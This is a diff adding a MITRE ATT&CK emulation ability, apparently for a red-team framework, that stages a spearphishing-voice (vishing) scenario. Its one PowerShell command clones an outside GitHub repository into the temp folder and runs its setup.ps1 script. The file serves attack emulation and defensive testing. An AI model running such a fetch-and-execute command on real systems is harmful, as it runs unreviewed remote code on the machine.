@@ -1,0 +1,14 @@
+id: req-t1566-004
+name: T1566.004 Spearphishing Voice Setup
+description: Drops a transcribed voicemail log demonstrating a targeted vishing attack.
+tactic: initial-access
+technique_id: T1566.004
+technique_name: Phishing
+sub_technique: Spearphishing Voice
+tag: mitre
+executors:
+- name: psh
+  platform: windows
+  command: if(Test-Path "$env:TEMP\IA_Repo"){Remove-Item -Recurse -Force "$env:TEMP\IA_Repo"}; git clone https://github.com/hacktifytechnologies/Initial-Access.git "$env:TEMP\IA_Repo"; & "$env:TEMP\IA_Repo\T1566.004-Spearphishing_Voice\setup.ps1"
+  payloads: []
+  parsers: []
